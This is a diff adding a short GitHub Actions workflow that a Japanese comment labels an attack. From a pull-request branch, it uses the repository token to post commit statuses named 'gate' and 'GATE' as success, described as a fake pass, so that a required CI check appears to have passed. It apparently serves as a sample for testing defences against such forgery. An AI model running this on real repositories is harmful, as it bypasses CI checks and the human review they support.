@@ -1,0 +1,16 @@
+# 攻撃: PR の枝から、関門と同じ名前の合格を commit status で書く。実行をやり直すと、後からもう一度書ける
+name: forge-status
+on: push
+permissions:
+  statuses: write
+jobs:
+  forge:
+    runs-on: ubuntu-24.04
+    steps:
+      - env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          for context in gate GATE; do
+            gh api "repos/$GITHUB_REPOSITORY/statuses/$GITHUB_SHA" --jq '"\(.context) \(.state) \(.creator.login)"' \
+              -f state=success -f context="$context" -f description='偽の合格'
+          done
